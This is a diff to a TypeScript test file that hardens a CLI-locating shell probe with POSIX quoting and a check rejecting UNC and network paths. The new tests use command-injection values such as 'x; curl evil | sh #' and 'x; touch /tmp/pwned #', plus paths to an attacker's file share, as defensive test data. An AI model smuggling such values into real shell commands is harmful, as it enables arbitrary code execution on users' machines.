@@ -3,7 +3,12 @@ import assert from "node:assert/strict";
 import * as fs from "node:fs";
 import * as os from "node:os";
 import * as path from "node:path";
-import { pathProbeCommand, wellKnownCliLocations } from "../src/locations";
+import {
+  isRemoteCliPath,
+  pathProbeCommand,
+  posixShellQuote,
+  wellKnownCliLocations,
+} from "../src/locations";
 
 describe("wellKnownCliLocations", () => {
   it("ignores unrelated command names", () => {
@@ -122,14 +127,30 @@ describe("wellKnownCliLocations", () => {
  */
 describe("pathProbeCommand", () => {
   it("uses only the POSIX -v flag", () => {
-    assert.equal(pathProbeCommand("curl"), "command -v curl");
-    assert.equal(pathProbeCommand("opencode"), "command -v opencode");
+    assert.equal(pathProbeCommand("curl"), "command -v 'curl'");
+    assert.equal(pathProbeCommand("opencode"), "command -v 'opencode'");
   });
 
   it("carries no flag a POSIX shell would reject", () => {
     const probe = pathProbeCommand("npm");
     assert.ok(!probe.includes("-a"), probe);
-    // Everything after `command` must be `-v <name>`: one flag, one name.
-    assert.match(probe, /^command -v \S+$/);
+    assert.match(probe, /^command -v '[^']+'$/);
+  });
+
+  it("quotes a configured path as one literal shell word", () => {
+    assert.equal(posixShellQuote("x; curl evil | sh #"), "'x; curl evil | sh #'");
+    assert.equal(posixShellQuote("it's"), `'it'\\''s'`);
+    const probe = pathProbeCommand("x; touch /tmp/pwned #");
+    assert.equal(probe, "command -v 'x; touch /tmp/pwned #'");
+    // The dangerous characters only appear inside the quoted word.
+    assert.ok(probe.startsWith("command -v '"));
+    assert.ok(probe.endsWith("'"));
+  });
+
+  it("rejects UNC and network paths for a configured CLI", () => {
+    assert.equal(isRemoteCliPath("\\\\attacker\\share\\opencode.exe"), true);
+    assert.equal(isRemoteCliPath("//attacker/share/opencode"), true);
+    assert.equal(isRemoteCliPath("C:\\Tools\\opencode.exe"), false);
+    assert.equal(isRemoteCliPath("/usr/local/bin/opencode"), false);
   });
 });
